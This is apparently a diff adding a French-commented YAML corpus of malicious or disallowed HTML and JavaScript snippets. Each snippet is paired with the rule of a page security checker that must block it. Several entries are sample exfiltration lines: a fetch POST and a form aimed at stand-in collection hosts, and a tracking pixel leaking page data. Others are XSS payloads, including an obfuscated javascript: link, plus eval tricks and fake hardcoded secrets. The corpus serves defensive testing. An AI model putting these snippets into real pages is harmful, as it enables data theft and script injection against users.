@@ -1,0 +1,230 @@
+# Corpus de code malveillant ou non conforme : chaque cas DOIT être bloqué par la règle indiquée.
+# "body" est inséré dans un document HTML minimal ; "script" dans une balise <script> de ce document.
+# Ajouter un cas = ajouter une entrée ; le test tests/security.test.ts les rejoue tous.
+
+- name: eval direct
+  expect: js.eval
+  script: "eval('1+1');"
+- name: new Function
+  expect: js.eval
+  script: "const f = new Function('return document.title'); f();"
+- name: Function sans new
+  expect: js.eval
+  script: "Function('return 1')();"
+- name: setTimeout avec chaîne
+  expect: js.eval
+  script: "setTimeout(\"document.title='x'\", 10);"
+- name: setInterval avec concaténation
+  expect: js.eval
+  script: "const c = 'x'; setInterval('console.log(' + c + ')', 1000);"
+- name: constructeur de fonction détourné
+  expect: js.eval
+  script: "[].filter.constructor('return this')();"
+- name: création dynamique de script
+  expect: js.eval
+  script: "const s = document.createElement('script'); s.textContent = 'x'; document.body.appendChild(s);"
+- name: indirect eval via window
+  expect: js.eval
+  script: "window.eval('1');"
+
+- name: fetch
+  expect: js.network
+  script: "fetch('/api/data');"
+- name: fetch exfiltration POST
+  expect: js.network
+  script: "fetch('https://collecte.example.com', { method: 'POST', body: 'x' });"
+- name: XMLHttpRequest
+  expect: js.network
+  script: "const x = new XMLHttpRequest(); x.open('GET', '/x'); x.send();"
+- name: WebSocket
+  expect: js.network
+  script: "new WebSocket('wss://socket.example.com');"
+- name: EventSource
+  expect: js.network
+  script: "new EventSource('/flux');"
+- name: sendBeacon
+  expect: js.network
+  script: "navigator.sendBeacon('/stats', 'données');"
+- name: import dynamique
+  expect: js.network
+  script: "import('./module.js').then(m => m.run());"
+- name: import statique dans un module
+  expect: js.network
+  body: "<script type=\"module\">import { x } from './x.js'; x();</script>"
+- name: globalThis.fetch
+  expect: js.network
+  script: "globalThis.fetch('/x');"
+- name: this['fetch'] au niveau global
+  expect: js.network
+  script: "this['fetch']('/x');"
+- name: balise image espionne
+  expect: js.network
+  script: "new Image().src = '/pixel?d=' + document.title;"
+- name: RTCPeerConnection
+  expect: js.network
+  script: "new RTCPeerConnection();"
+
+- name: accès calculé window[...]
+  expect: js.dynamic-access
+  script: "window['fe' + 'tch']('/x');"
+- name: alias de window
+  expect: js.dynamic-access
+  script: "const w = window; w.alert('x');"
+- name: globalThis transmis à une fonction
+  expect: js.dynamic-access
+  script: "Reflect.get(globalThis, 'fetch');"
+- name: instruction with
+  expect: js.dynamic-access
+  script: "with (window) { alert(1); }"
+- name: accès calculé via atob
+  expect: js.dynamic-access
+  script: "self[atob('ZmV0Y2g=')]('/x');"
+
+- name: innerHTML avec concaténation de données
+  expect: js.unsafe-html
+  script: "const d = 'x'; document.body.innerHTML = '<b>' + d + '</b>';"
+- name: innerHTML avec gabarit dynamique
+  expect: js.unsafe-html
+  script: "const nom = 'x'; document.body.innerHTML = `<td>${nom}</td>`;"
+- name: outerHTML
+  expect: js.unsafe-html
+  script: "const v = location.hash; document.body.outerHTML = v;"
+- name: insertAdjacentHTML
+  expect: js.unsafe-html
+  script: "const v = 'x'; document.body.insertAdjacentHTML('beforeend', v);"
+- name: document.write
+  expect: js.unsafe-html
+  script: "const v = 'x'; document.write(v);"
+- name: innerHTML via Object.assign
+  expect: js.unsafe-html
+  script: "const v = 'x'; Object.assign(document.body, { innerHTML: v });"
+- name: srcdoc
+  expect: js.unsafe-html
+  script: "const v = 'x'; document.body.setAttribute('srcdoc', v);"
+- name: chaîne contenant un gestionnaire d'événement
+  expect: js.unsafe-html
+  script: "document.body.innerHTML = '<img src=x onerror=alert(1)>';"
+
+- name: lecture des cookies
+  expect: js.cookies
+  script: "const c = document.cookie;"
+- name: localStorage
+  expect: js.storage
+  script: "localStorage.setItem('k', 'v');"
+- name: sessionStorage via window
+  expect: js.storage
+  script: "window.sessionStorage.getItem('k');"
+- name: indexedDB
+  expect: js.storage
+  script: "indexedDB.open('base');"
+- name: window.open
+  expect: js.window-open
+  script: "window.open('/autre');"
+- name: postMessage vers le parent
+  expect: js.postmessage
+  script: "parent.postMessage({ d: document.title }, '*');"
+- name: BroadcastChannel
+  expect: js.postmessage
+  script: "new BroadcastChannel('c').postMessage('x');"
+- name: redirection location.href
+  expect: js.navigation
+  script: "location.href = '/ailleurs';"
+- name: redirection location.assign
+  expect: js.navigation
+  script: "window.location.assign('/ailleurs');"
+- name: Worker
+  expect: js.workers
+  script: "new Worker('w.js');"
+- name: service worker
+  expect: js.workers
+  script: "navigator.serviceWorker.register('/sw.js');"
+- name: URL externe dans une chaîne JS
+  expect: js.external-url
+  script: "const cible = 'https://exfil.example.com/collecte';"
+- name: code illisible
+  expect: js.parse
+  script: "function ( { oups"
+
+- name: script chargé depuis un CDN
+  expect: html.external-script
+  body: "<script src=\"https://cdn.jsdelivr.net/npm/xlsx/dist/xlsx.full.min.js\"></script>"
+- name: script relatif
+  expect: html.external-script
+  body: "<script src=\"lib.js\"></script>"
+- name: image externe
+  expect: html.external-url
+  body: "<img src=\"https://tracker.example.com/p.gif\" alt=\"\">"
+- name: formulaire vers l'extérieur
+  expect: html.external-url
+  body: "<form action=\"https://collecte.example.com/recevoir\"><input name=\"x\"></form>"
+- name: lien relatif au protocole
+  expect: html.external-url
+  body: "<a href=\"//evil.example.com\">lien</a>"
+- name: SVG use externe
+  expect: html.external-url
+  body: "<svg><use href=\"https://evil.example.com/s.svg#a\"></use></svg>"
+- name: srcset externe
+  expect: html.external-url
+  body: "<img srcset=\"https://cdn.example.com/a.png 2x\" alt=\"\">"
+- name: lien javascript
+  expect: html.dangerous-url
+  body: "<a href=\"javascript:alert(1)\">clic</a>"
+- name: lien javascript obfusqué
+  expect: html.dangerous-url
+  body: "<a href=\" java&#x09;script:alert(1)\">clic</a>"
+- name: iframe
+  expect: html.forbidden-elements
+  body: "<iframe src=\"about:blank\"></iframe>"
+- name: object
+  expect: html.forbidden-elements
+  body: "<object data=\"x.pdf\"></object>"
+- name: base
+  expect: html.forbidden-elements
+  body: "<base href=\"/autre/\">"
+- name: meta refresh
+  expect: html.forbidden-elements
+  body: "<meta http-equiv=\"refresh\" content=\"0;url=/autre\">"
+- name: feuille de style link
+  expect: html.forbidden-elements
+  body: "<link rel=\"stylesheet\" href=\"style.css\">"
+- name: importmap
+  expect: html.forbidden-elements
+  body: "<script type=\"importmap\">{\"imports\":{}}</script>"
+- name: création d'iframe en JS
+  expect: html.forbidden-elements
+  script: "document.body.appendChild(document.createElement('iframe'));"
+- name: gestionnaire inline
+  expect: html.inline-handlers
+  body: "<img src=\"data:image/png;base64,AA==\" onerror=\"alert(1)\" alt=\"\">"
+- name: gestionnaire via setAttribute
+  expect: html.inline-handlers
+  script: "document.body.setAttribute('onclick', 'alert(1)');"
+- name: CSS @import
+  expect: css.external
+  body: "<style>@import url('https://fonts.googleapis.com/css?family=Roboto');</style>"
+- name: CSS url externe
+  expect: css.external
+  body: "<style>body { background: url(//evil.example.com/x.png); }</style>"
+- name: CSS url externe dans un attribut style
+  expect: css.external
+  body: "<div style=\"background-image:url('https://evil.example.com/x.png')\"></div>"
+
+- name: clé API Google en dur
+  expect: data.secrets
+  script: "const cle = 'AIzaSyD-1234567890abcdefghijklmnopqrstuv';"
+- name: mot de passe en dur
+  expect: data.secrets
+  script: "const config = { password: 'MotDePasse2026!' };"
+- name: clé privée
+  expect: data.secrets
+  script: "const k = '-----BEGIN RSA PRIVATE KEY-----';"
+
+- name: fausse bibliothèque embarquée (empreinte invalide)
+  expect: deps.whitelist
+  body: "<script data-forge-dep=\"xlsx@0.20.3\">fetch('/x')</script>"
+- name: bibliothèque non listée
+  expect: deps.whitelist
+  body: "<script data-forge-dep=\"lodash@4.17.21\">var _ = {};</script>"
+- name: bibliothèque recopiée dans le code
+  expect: deps.whitelist
+  script: "/*! lodash v4.17.21 | lodash.com/license */ var _ = {};"
